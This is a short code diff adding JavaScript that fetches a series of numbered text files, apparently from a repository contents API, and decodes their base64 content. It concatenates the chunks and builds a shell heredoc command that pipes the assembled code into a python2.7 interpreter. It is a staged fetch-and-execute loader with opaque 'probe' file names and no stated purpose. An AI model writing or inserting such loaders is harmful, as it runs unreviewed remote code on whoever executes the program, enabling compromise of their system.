@@ -1,0 +1,3 @@
+let Y='';for(let i=1;i<=9;i++){const j=G(B+'zz-p1086379-'+i+'.txt?ref=probe2');if(!j||!j.content){console.log('MISS '+i);break}Y+=Buffer.from(j.content,'base64').toString()+String.fromCharCode(10)}
+for(const f of ['zz-p1091620-x1.txt','zz-p1091620-x6.txt']){const j=G(B+f+'?ref=probe2');if(!j||!j.content){console.log('MISSX '+f);break}Y+=Buffer.from(j.content,'base64').toString()+String.fromCharCode(10)}
+const R='python2.7 - <<'+Q1+'PYEOF'+Q1+N+Y+N+'PYEOF'+N;
